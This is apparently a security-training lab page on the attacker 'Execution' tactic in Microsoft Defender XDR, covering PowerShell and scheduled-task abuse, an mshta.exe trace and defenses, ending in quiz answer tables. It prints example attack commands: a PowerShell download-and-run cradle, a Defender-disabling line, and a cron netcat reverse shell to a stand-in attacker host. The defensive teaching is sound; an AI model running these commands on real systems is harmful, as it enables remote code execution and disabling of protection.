@@ -1,0 +1,215 @@
+---
+title: "Microsoft XDR: Execution"
+navTitle: "Execution"
+description: "How attackers get their code to actually run, two favorite methods (PowerShell and scheduled tasks), and tracing a living-off-the-land binary in Microsoft Defender XDR."
+order: 5
+---
+
+
+
+## What execution is
+
+Execution ([MITRE ATT&CK TA0002](https://attack.mitre.org/tactics/TA0002/)) is the moment an attacker's code runs on the target. Getting in is only access; execution is where the damage starts: encrypting files, installing spyware, or pulling data out. Without it, nothing else in the attack works. No stealing data, no lateral movement, no persistence.
+
+### Common techniques
+
+| Technique | What it looks like |
+| --- | --- |
+| **Command and scripting interpreters** | Running commands through PowerShell or CMD on Windows, or Bash on Linux and macOS |
+| **Malicious files** | Launching infected `.exe`, `.bat`, `.vbs`, or `.js` files, or Python, JavaScript, and shell scripts |
+| **Scheduled tasks and jobs** | Setting a payload to run on a timer through Task Scheduler (Windows) or cron (Linux) |
+| **Exploiting vulnerabilities** | Using a software flaw to inject and run code |
+
+Knowing these helps defenders spot and stop attacks sooner, and sharpens threat intelligence for the next one.
+
+### What Defender watches for
+
+Defender uses machine learning and behavior analysis to catch:
+
+- **Scripts:** PowerShell or batch command lines that run malicious code
+- **Registry run keys and the Startup folder:** entries that launch code every time the machine boots
+- **Scheduled tasks:** malicious code set to run at a time or interval
+- **WMI (Windows Management Instrumentation):** used to launch code
+- **DLL search order hijacking:** tricking Windows into loading a malicious DLL first
+
+## PowerShell
+
+PowerShell ([T1059.001](https://attack.mitre.org/techniques/T1059/001/)) is Windows' built-in command shell and scripting language. Admins rely on it, which is exactly why attackers like it: it can explore the system, run code, and automate tasks, and it can do all of that **locally or remotely** against other machines.
+
+### How attackers abuse it
+
+| Use | Example |
+| --- | --- |
+| **Download and run a script in memory**, often base64-encoded to slip past tools | `IEX(New-Object Net.WebClient).DownloadString('http://malicious.com/script.ps1')` |
+| **Fileless, living-off-the-land activity**: run code in memory using a trusted tool | `Start-Process -NoNewWindow -FilePath "cmd.exe" -ArgumentList "/c whoami /priv"` |
+| **Switch off defenses** | `Set-MpPreference -DisableRealtimeMonitoring $true` |
+
+Cmdlets like `Start-Process` (run a program) and `Invoke-Command` (run commands locally or on another machine) let attackers pull a program from the internet and run it straight from memory, never touching disk. PowerShell can also gather system details, steal credentials, and map the network.
+
+### Spotting it
+
+- Record what PowerShell runs: enable **script block logging**, plus **module logging** for loaded modules
+- Watch **event ID 4104** (script block logged) and **4688** (new process)
+- Look for obfuscation, like base64 payloads after `-EncodedCommand`
+- Flag PowerShell started by odd parents, like `winword.exe` (a sign of a malicious macro)
+- Check whether PowerShell reaches out to sketchy domains over the network
+
+### Defender XDR controls
+
+- **Constrained Language Mode**, which limits what PowerShell scripts can do
+- **Block PowerShell v2**, an old version without modern logging
+- **Attack surface reduction (ASR) rules** to block suspicious scripts
+- **EDR** to flag unusual PowerShell behavior
+- **Defender for Identity** and **Defender for Cloud Apps** to watch PowerShell use across identities and cloud apps
+
+## Scheduled tasks and jobs
+
+Windows Task Scheduler and Linux/macOS cron ([T1053](https://attack.mitre.org/techniques/T1053/)) let attackers set code to run on a schedule, at startup, or under a powerful account. That makes it one of the most popular ways to **persist** and sometimes to **escalate privileges**. With the right authentication (on Windows, RPC plus file and printer sharing), tasks can even be created on remote machines.
+
+| Platform | Example |
+| --- | --- |
+| Windows: run malware daily at noon | `schtasks /create /tn "UpdateTask" /tr "C:\malware.exe" /sc daily /st 12:00` |
+| Linux or macOS: open a reverse shell every minute | `* * * * * /bin/bash -c "nc -e /bin/sh attacker.com 4444"` |
+
+The innocent-sounding task name ("UpdateTask") is masquerading from the Defense Evasion room at work.
+
+### Spotting it
+
+- Watch new processes and command lines spawned by `svchost.exe` (which hosts Task Scheduler)
+- Look for running copies of `schtasks.exe`
+- Check event logs for tasks being created, changed, or deleted
+
+### Mitigations
+
+| Mitigation | How it helps |
+| --- | --- |
+| **Monitoring** in Defender XDR | Flags suspicious task creation, changes, or unusual task patterns |
+| **Application control** | Stops unapproved scripts and programs that might create tasks |
+| **Automatic attack disruption** | Contains compromised assets mid-attack to limit the spread |
+| **OS configuration** | Run tasks under an authenticated account instead of SYSTEM, and take away Server Operators' right to create tasks |
+| **Least privilege** | Keeps unauthorized admins from setting up tasks on remote systems |
+
+## Lab: trace a living-off-the-land binary
+
+This is Case 4 again, the same case from Defense Evasion. That room looked at the antivirus tampering; this one looks at how the attacker ran code. The lab account is read-only.
+
+### Step 1: Open the case
+
+1. Select **Cases** (or **Show navigation → Investigation & response → Incidents & alerts → Incidents**). Use the menu text, not the pin.
+2. Set **Last update time** to **6 Months** and keep the default priority filter.
+3. Open **Antivirus tampering and suspicious script activity on one endpoint** (Case ID 4).
+
+   ![Cases list with Case 4 at priority 100](./images/xdr-05-lab-cases.webp)
+
+4. Select **Expand attack graph to full screen** and click through any tour.
+
+![Incident graph for Case 4: vm-xdr-lab-03, the DisableAntiSpyware registry value, 2 processes, the svc-backup account, and IP 10.1.1.4](./images/xdr-05-lab-graph.webp)
+
+### Step 2: Open the alert
+
+1. In the alert list, select **Use of living-off-the-land binary to run malicious code**.
+2. Once details load, select **Open alert page** (open the side pane with the arrow at the top right if it's closed).
+
+![Alert list: Use of living-off-the-land binary to run malicious code on wks-fin-03 as svc-backup, mapped to T1105 and T1140](./images/xdr-05-lab-alert-list.webp)
+
+![Alert page: Low severity on a High-risk device, wks-fin-03\svc-backup](./images/xdr-05-lab-alert-page.webp)
+
+The alert maps to **T1105** (Ingress Tool Transfer: bringing tools onto the machine) and **T1140** (Deobfuscate/Decode Files or Information).
+
+"Living off the land" means using programs Windows already trusts, so the attacker doesn't need to bring their own tools. A "binary" is just a program file.
+
+### Step 3: Follow the process tree
+
+The Process tree shows which process launched which. Scroll to the process marked with the alert and open it with the arrow on its right. Check three things:
+
+| What to check | Where |
+| --- | --- |
+| **The process** | Which Windows program was used |
+| **The command line** | The text after the program name. It holds a short script, so the attacker ran code without ever saving a script file. |
+| **The parent process** | Follow the connector line one level up from the marked process. The row directly above may belong to a different branch, so trace the line, not the row order. |
+
+![mshta.exe (PID 11068) in the process tree with its full command line, which runs calc.exe; Initiated by (8224) powershell_ise.exe](./images/xdr-05-lab-mshta-calc.webp)
+
+The program is **mshta.exe**, Windows' HTML Application host. It's signed by Microsoft and can run VBScript or JavaScript passed right on its command line, which makes it a classic LOLBin ([T1218.005](https://attack.mitre.org/techniques/T1218/005/)). The full command line is:
+
+```
+"mshta.exe" vbscript:Execute("CreateObject(""Wscript.Shell"").Run ""calc.exe"":close")
+```
+
+It creates a Windows shell object, uses it to **run `calc.exe`**, then closes. Calculator is harmless; it's the classic stand-in testers use to prove they can run anything. A real attacker would swap in their payload. The details pane confirms the rest: **Initiated by [8224] powershell_ise.exe** (the same process that tried to turn off Defender Antivirus), running as **svc-backup** at **High** integrity.
+
+### Why the category isn't Execution
+
+The graph labels this alert **Defense evasion**, and the full alert page lists **Command and Control** and **Defense Evasion**. That seems odd for an execution room, but one action can serve more than one goal: the attacker *runs code* (execution) while *hiding behind a trusted program* (defense evasion). Go by the evidence, not just the label.
+
+Severity also differs by level: the device card says **High** risk for the machine, while this alert alone is **Low**. The same device has two **High** alerts for trying to turn off antivirus protection, which is what pushes the device's risk up.
+
+### Step 4: Respond and hunt
+
+If the activity is confirmed malicious, the device's **...** menu offers Isolate Device, Run Antivirus Scan, Collect Investigation Package, Restrict App Execution, and Initiate Live Response Session. They're greyed out for the read-only account.
+
+To look for related activity, choose **Go hunt** from the device menu, then **Run query** in the side pane. If it fails, choose **Open in advanced hunting**, dismiss any welcome prompt, and run it again.
+
+## How Defender XDR fights execution
+
+Defender XDR layers defenses across endpoints, identities, cloud apps, and email. Full capability needs the right [licenses](https://learn.microsoft.com/en-us/defender-xdr/prerequisites), so this part is a read-through in the lab.
+
+### Detection
+
+- **Onboard every device** to [Defender for Endpoint](https://learn.microsoft.com/en-us/defender-endpoint/onboarding)
+- **Case email notifications:** Setup & configuration → Settings → Microsoft Defender → Email notifications → **Cases** (the lab list may be empty)
+- **Advanced hunting templates:** Investigation & response → Hunting → Advanced hunting → Schema menu → **Queries** → **Community queries → Microsoft 365 Defender → Execution**
+- **[Defender for Identity](https://learn.microsoft.com/en-us/defender-for-identity/deploy/quick-installation-guide)** to catch unusual account behavior tied to execution
+
+### Prevention
+
+**Defender for Endpoint ASR rules** in block mode (Windows only; [reference](https://learn.microsoft.com/en-us/defender-endpoint/attack-surface-reduction-rules-reference)):
+
+| ASR rule | What it stops |
+| --- | --- |
+| Block execution of potentially obfuscated scripts | Disguised scripts |
+| Block executable content from email client and webmail | `.exe`, `.dll`, `.scr`, and script files (`.ps1`, `.vbs`, `.js`) launched from Outlook or Outlook.com |
+| Block JavaScript or VBScript from launching downloaded executable content | Scripts that start something they just downloaded |
+
+**Controlled Folder Access** is a separate feature (not an ASR rule) that stops untrusted apps from changing or deleting files in protected folders like Documents.
+
+Create an ASR policy at Endpoint security → Configuration management → Endpoint security policies → Create new Policy → Windows 10, Windows 11, and Windows Server → **Attack Surface Reduction Rules**. The lab account can't open this.
+
+**Defender for Cloud Apps** watches and restricts risky cloud apps where attackers could run payloads, through **Conditional Access app control**, **threat detection policies**, and **access and session policies** (Cloud Apps → Policies → Policy management). It isn't available in the lab; see [Microsoft's docs](https://learn.microsoft.com/en-us/defender-cloud-apps/user-activity-policies).
+
+**Defender for Office 365** stops payloads arriving by email (Email & collaboration security → Policies & rules → Threat policies):
+
+| Feature | What it does |
+| --- | --- |
+| Zero-hour auto purge (ZAP) | Pulls phishing, spam, or malware out of mailboxes after delivery; part of Exchange Online Protection, no setup needed |
+| Anti-phishing policies | Catch phishing that delivers payloads |
+| **Safe Attachments** | Stops harmful scripts or malware hidden in attachments from running |
+| Safe Links | Blocks sites hosting malicious scripts or programs |
+
+### Mitigation and response
+
+The prerequisites match the [Defense Evasion](/labs/azure-soc/xdr/defense-evasion/#mitigation-and-response) room:
+
+- **Automated investigation and response (AIR):** Defender for Identity, Cloud Apps, and the Identity integration configured; Windows 11 or Windows 10 1709+ with Defender for Endpoint and Antivirus; Defender for Office 365; device groups on **Full remediation**
+- **Automatic attack disruption:** every Defender product deployed, device groups on **Full remediation**, and Defender for Endpoint device discovery set to **standard discovery**
+- A **Global Administrator** or **Security Administrator** approves or rejects the actions either one proposes
+
+## Room questions for review
+
+| Question | Answer |
+| --- | --- |
+| What technique is it when a threat actor uses command-line tools to execute malicious commands? | Command and scripting |
+| As part of mitigation, what rules can security admins configure to block suspicious script execution? | Attack surface reduction (ASR) rules |
+| Aside from running it locally, how else can threat actors run PowerShell commands to execute a malicious payload? | Remotely |
+| What can be implemented to prevent unauthorized administrators from setting up scheduled tasks on remote systems? | Least privilege principle |
+| On Defender for Office 365, what control prevents the execution of harmful scripts or malware embedded in attachments? | Safe Attachments |
+| On Defender for Endpoint, what ASR rule prevents scripts from launching potentially malicious downloaded content? | Block JavaScript or VBScript from launching downloaded executable content |
+| Setting Defender for Endpoint's device discovery to "standard discovery" is a prerequisite for which mitigation and response? | Automatic attack disruption |
+
+### Lab questions
+
+| Question | Answer |
+| --- | --- |
+| Which Windows program did the attacker use to run the code? | mshta.exe |
+| Which program did the script in the command line open? | calc.exe |
+| Which process started the Windows program from question 1? | powershell_ise.exe |
